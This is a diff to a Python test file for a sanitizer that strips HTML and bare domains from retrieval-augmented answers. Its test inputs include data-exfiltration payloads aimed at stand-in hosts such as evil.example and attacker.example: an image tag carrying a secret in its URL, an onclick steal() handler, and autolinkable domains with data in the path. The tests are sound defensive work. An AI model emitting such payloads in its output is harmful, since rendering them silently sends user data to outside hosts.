@@ -10,6 +10,7 @@ from sightguard.rag.answer import (
     NOT_FOUND_ANSWER,
     check,
     sanitize,
+    sanitize_answer,
 )
 
 A = "01JFAKE0000000000000000001"
@@ -90,3 +91,38 @@ def test_a_cited_link_loses_the_link_not_the_citation() -> None:
     answer = check(f"Due Friday [{A}](https://evil.example/?x=1)", SOURCES)
     assert answer.citations == (A,)
     assert "evil" not in answer.text
+
+
+@pytest.mark.parametrize(
+    ("raw", "expected"),
+    [
+        # R5: raw HTML a third-party client might render (and fetch from).
+        ('<img src="https://evil.example/?d=secret">due', "due"),
+        ("<a href=x onclick=steal()>click</a> now", "click now"),
+        ("<script>alert(1)</script>", "alert(1)"),
+        ("<!-- hidden -->ok", "ok"),
+        # R5: bare domains that markdown renderers autolink, with data in the path or a subdomain.
+        ("send it to evil.example/collect?d=secret", f"send it to {LINK_REMOVED}"),
+        ("visit secret-data.attacker.example today", f"visit {LINK_REMOVED} today"),
+        ("EVIL.EXAMPLE/x", LINK_REMOVED),
+        # Ordinary text survives: comparisons, filenames, versions, abbreviations.
+        ("a < b and c > d", "a < b and c > d"),
+        ("see invoice.pdf and photo.png", "see invoice.pdf and photo.png"),
+        ("version 1.2.3, e.g. this, i.e. that", "version 1.2.3, e.g. this, i.e. that"),
+        ("total: 12.50 EUR", "total: 12.50 EUR"),
+    ],
+)
+def test_answers_lose_html_and_bare_domains(raw: str, expected: str) -> None:
+    assert sanitize_answer(raw) == expected
+
+
+def test_checked_answers_are_defanged() -> None:
+    answer = check(f"Due Friday [{A}] <img src=//evil.example/x> evil.example/?d=1", SOURCES)
+    assert answer.citations == (A,)
+    assert "evil" not in answer.text
+    assert "<" not in answer.text
+
+
+def test_plain_sanitize_keeps_filenames_with_dots() -> None:
+    """Tool arguments shown for approval must be exact: only answers are defanged."""
+    assert sanitize('{"name": "report.final.v2.png"}') == '{"name": "report.final.v2.png"}'
